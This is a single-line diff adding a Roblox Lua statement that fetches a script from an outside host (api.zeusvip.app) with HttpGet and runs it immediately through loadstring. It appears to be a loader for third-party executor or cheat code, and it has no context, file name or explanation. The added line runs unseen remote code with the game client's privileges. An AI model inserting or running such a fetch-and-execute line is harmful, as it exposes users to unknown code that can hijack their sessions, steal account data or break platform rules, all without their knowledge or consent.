@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.zeusvip.app/c/b17f63112445a621.lua"))()
